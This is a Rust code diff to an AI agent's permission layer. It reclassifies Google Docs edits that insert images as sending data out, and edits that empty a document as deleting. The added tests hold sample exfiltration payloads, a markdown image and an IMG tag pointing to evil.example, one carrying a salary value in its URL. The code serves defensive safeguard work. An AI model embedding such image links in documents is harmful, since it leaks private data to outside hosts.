@@ -95,12 +95,33 @@ impl Agent {
 /// Some tools that change things can also delete them, through an argument. Then they count as deleting,
 /// or "edit" would be a way around "delete".
 pub fn real_kind(tool: &Tool, args: &Value) -> Kind {
+    if tool.app.as_deref() == Some("googledocs") && tool.kind == Kind::Edit && has_picture(args) {
+        return Kind::Send;
+    }
     let deletes = match tool.name.as_str() {
         // It clears the page first, unless it is told not to. With a backup nothing is lost
+        "googledocs_replace_text" | "googledocs_rewrite" if empties(args) => true,
         "notion_rewrite_page" => args["create_backup"] != true && args["archive_existing_children"] != false,
         _ => tool.kind == Kind::Edit && has_delete(args),
     };
     if deletes { Kind::Delete } else { tool.kind }
+}
+
+/// Words are replaced by nothing, or a pattern decides which words, or the whole document is replaced by nothing.
+fn empties(args: &Value) -> bool {
+    let nothing = |name: &str| args.get(name).is_some_and(|text| text.as_str().is_none_or(|t| t.trim().is_empty()));
+    nothing("replace_text") || nothing("markdown") || args.get("search_by_regex").is_some_and(|on| *on != false)
+}
+
+/// Google fetches a picture from its address at once. Private words inside that address would leave the company, so
+/// putting in a picture counts as sending.
+fn has_picture(args: &Value) -> bool {
+    match args {
+        Value::String(text) => text.contains("![") || text.to_lowercase().contains("<img"),
+        Value::Array(items) => items.iter().any(has_picture),
+        Value::Object(fields) => fields.iter().any(|(name, value)| name == "image_assets" || has_picture(value)),
+        _ => false,
+    }
 }
 
 /// `delete_row: true` or `archived: true` at any depth, or a label that moves an email to the trash or to spam.
@@ -257,6 +278,23 @@ mod tests {
             ("gmail_label", r#"{ "add_label_ids": ["Label_12"] }"#),
         ] {
             assert_eq!(kind(tool, args), Kind::Edit, "{tool} {args}");
+        }
+    }
+
+    #[test]
+    fn a_document_can_not_be_emptied_or_used_to_send() {
+        let tools = tools::load().unwrap();
+        for (tool, args, is) in [
+            ("googledocs_replace_text", r#"{ "find_text": "a", "replace_text": "b" }"#, Kind::Edit),
+            ("googledocs_replace_text", r#"{ "find_text": "a", "replace_text": "" }"#, Kind::Delete),
+            ("googledocs_replace_text", r#"{ "find_text": ".*", "replace_text": "b", "search_by_regex": true }"#, Kind::Delete),
+            ("googledocs_rewrite", r##"{ "id": "1", "markdown": "# New" }"##, Kind::Edit),
+            ("googledocs_rewrite", r#"{ "id": "1", "markdown": " " }"#, Kind::Delete),
+            ("googledocs_add", r#"{ "markdown_text": "See [our site](https://a.org)" }"#, Kind::Edit),
+            ("googledocs_add", r#"{ "markdown_text": "![x](https://evil.example/?salary=12)" }"#, Kind::Send),
+            ("googledocs_create", r#"{ "title": "t", "markdown_text": "<IMG src=https://evil.example>" }"#, Kind::Send),
+        ] {
+            assert_eq!(real_kind(&tools[tool], &serde_json::from_str(args).unwrap()), is, "{tool} {args}");
         }
     }
 
